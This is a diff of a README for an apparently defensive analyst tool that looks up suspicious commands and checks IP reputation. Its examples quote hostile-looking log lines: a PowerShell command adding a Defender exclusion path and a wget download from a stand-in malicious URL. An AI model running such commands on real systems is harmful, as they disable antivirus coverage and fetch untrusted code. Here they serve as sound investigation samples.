@@ -26,16 +26,17 @@ To query IP, Domain, and Hash using vendor API keys, the API key is required. Fo
 
 ## Example use case:
 
-1. Suspicious PowerShell logs show:
+* Suspicious PowerShell logs show:
 Set-MpPreference -ExclusionPath "C:\users\public\documents\sucmra"
 
 A user can highlight and select the "Find command information" option and will be able to view the syntax and parameters of the command.
 
-2. Suspicious IP address from the firewall logs:
+* Suspicious IP address from the firewall logs:
 x.x.x.x
+
 A user can highlight and select the "IP scan using vendor API keys" option and will be able to view IP reputation and data from vendors.
 
-3. Suspicous linux command show:
+* Suspicous linux command show:
 wget http://malicious_url -O
 A user can highlight and select the "Find command information" option and will be able to view the syntax and parameters of the command.
 
